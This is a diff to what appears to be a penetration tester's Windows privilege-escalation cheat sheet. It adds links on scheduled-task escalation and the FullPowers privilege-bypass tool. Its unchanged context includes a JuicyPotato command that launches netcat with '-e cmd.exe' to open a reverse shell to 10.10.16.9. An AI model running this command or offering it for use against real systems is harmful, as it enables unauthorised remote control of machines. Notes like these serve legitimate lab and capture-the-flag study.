@@ -6,6 +6,11 @@
 
 `tasklist /svc`
 
+# Scheduled Tasks
+* https://steflan-security.com/windows-privilege-escalation-scheduled-tasks/
+### By pass restricted set of privileges
+* https://github.com/A1vinSmith/FullPowers
+
 ```
 .\JuicyPotato.exe -t * -p c:\windows\system32\cmd.exe -a "/c c:\temp\nc.exe 10.10.16.9 80 -e cmd.exe" -l 1337
 ````
